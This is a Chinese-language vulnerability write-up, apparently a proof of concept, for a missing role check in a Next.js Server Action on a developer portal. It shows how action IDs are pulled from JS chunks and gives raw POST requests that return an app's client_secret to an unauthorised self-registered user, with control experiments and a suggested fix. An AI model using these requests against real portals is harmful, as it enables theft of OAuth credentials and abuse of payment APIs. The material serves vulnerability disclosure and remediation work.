@@ -1,0 +1,64 @@
+# Next.js Server Action 角色校验缺失 → client_secret 明文回吐
+
+## 0. 组件与入口
+- 目标：Next.js App Router 开发者门户（页面 /<locale>/myapps/<appId>，应用列表 /<locale>/myapps，创建 /<locale>/myapps/create?gateway=<connectionId>）
+- 敏感操作以业务 Server Action 实现，前端用 createServerReference 引用。
+
+## 1. 前置条件
+- 可匿名自助注册的开发者账号（本例注册无需邮箱验证），登录后仅 `Authenticated User` 角色，`organizationId=null`、`isAdmin=false`。
+- 一个属于该账号的应用 appId，及其 gateway connectionId（从 ?gateway= 参数取得）。
+- 页面 HTML 里存在角色提示，例如：
+  <p>secretByRole: "O seu papel na organização não dá acesso ao client secret. Peça ao admin da organização."</p>
+  CLIENT SECRET 单元格渲染为 24 个 ●，无 reveal 按钮（canReveal=false）。
+
+## 2. 从 chunk 取 action id
+```
+grep -o 'createServerReference("\([0-9a-f]\{40,\}\)"[^)]*"[A-Za-z]*"' /path/to/0f-*.js
+# 命中：createServerReference("60c3f063f9fd9c62ffc8a11bb4255f45fd19aba5e9", ..., "revealAppSecret")
+# 前端 gating：reveal: e.hasSecret && b ? () => u(c, e.id) : void 0
+```
+
+## 3. 创建应用（如需）
+```
+POST https://<HOST>/<locale>/myapps/create?gateway=<CONNECTION_ID>
+Next-Action: 70183da00209881e7da0d05b15f8d4080735771666
+Content-Type: text/plain;charset=UTF-8
+Accept: text/x-component
+Cookie: auth_session=<SESSION>
+
+["<CONNECTION_ID>",{"name":"<NAME>","description":"<DESC>","extraInfo":"","apis":[<API_IDS>]},{"tierSlug":null}]
+```
+→ 200 text/x-component；/myapps 列表出现新应用（实测状态直接 APROVADO，并给出 client_id）。
+
+## 4. 越权读取 secret（核心）
+```
+POST https://<HOST>/<locale>/myapps/<APPID>
+Next-Action: 60c3f063f9fd9c62ffc8a11bb4255f45fd19aba5e9
+Content-Type: text/plain;charset=UTF-8
+Accept: text/x-component
+Cookie: auth_session=<SESSION>
+
+["<CONNECTION_ID>","<APPID>"]
+```
+回显：
+```
+HTTP/2 200
+content-type: text/x-component
+
+0:{"a":"$@1", ...}
+1:{"secret":"<REDACTED>"}
+```
+
+## 5. 对照实验（证明真实业务分支）
+| body | 结果 |
+|---|---|
+| `["<APPID>"]` | `{"error":"App não encontrado."}` |
+| `[{"appId":"<APPID>"}]` | `{"error":"App não encontrado."}` |
+| `["<APPID>","<CONNECTION_ID>"]` | `{"error":"Falha de rede."}` |
+| `["<CONNECTION_ID>","<APPID>"]` | `{"secret":"..."}` |
+
+## 6. 影响
+client_secret + client_id 可换取 OAuth token，调用门户开放的产品 API（OAuth / 收款等）。门户宣称的「secret 不暴露给浏览器 / 组织角色不足不可查看」完全失效。
+
+## 7. 修复视角（供研判，不是利用）
+服务端 action 内应同时校验 `userRoles ∩ {owner,admin} ⊆ allowed`，而不是仅按 (connectionId, appId) 归属查询即返回 secret。
